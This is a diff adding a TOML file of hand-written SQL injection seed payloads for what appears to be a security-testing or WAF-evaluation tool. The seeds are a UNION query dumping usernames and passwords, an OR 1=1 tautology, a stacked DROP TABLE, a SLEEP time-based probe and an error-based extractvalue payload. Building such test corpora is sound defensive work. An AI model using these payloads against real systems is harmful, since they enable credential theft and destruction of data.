@@ -1,0 +1,57 @@
+# SPDX-FileCopyrightText: 2026 0x00spor3
+# SPDX-License-Identifier: Apache-2.0
+#
+# Hand-written SQLi seeds, one per family (plan §2.10). Injected as `?id=<payload>`.
+# The corpus `Triggers` of the `sqli` module are imported automatically on top of these
+# (source = "corpus:<id>"), so do not duplicate corpus cases here.
+
+[[seed]]
+id = "sqli-seed-union"
+module = "sqli"
+family = "union"
+payload = "1 UNION SELECT username,password FROM users-- -"
+context = "numeric"
+dialects = ["mysql", "postgres"]
+min_pl = 1
+source = "manual"
+
+[[seed]]
+id = "sqli-seed-tautology"
+module = "sqli"
+family = "tautology"
+payload = "' OR 1=1-- -"
+context = "string-single"
+dialects = ["mysql", "postgres"]
+min_pl = 1
+source = "manual"
+
+[[seed]]
+id = "sqli-seed-stacked"
+module = "sqli"
+family = "stacked"
+payload = "1; DROP TABLE users-- -"
+context = "numeric"
+dialects = ["postgres"]
+min_pl = 1
+source = "manual"
+
+[[seed]]
+id = "sqli-seed-time"
+module = "sqli"
+family = "time"
+payload = "1 AND SLEEP(5)"
+context = "numeric"
+dialects = ["mysql"]
+min_pl = 1
+source = "manual"
+
+# The DVWA D-1 vector: an error-based XPATH function exfiltrating through the error.
+[[seed]]
+id = "sqli-seed-error-fn"
+module = "sqli"
+family = "error-fn"
+payload = "1' AND extractvalue(1,concat(0x7e,(SELECT user())))-- -"
+context = "string-single"
+dialects = ["mysql"]
+min_pl = 1
+source = "pentest:D-1"
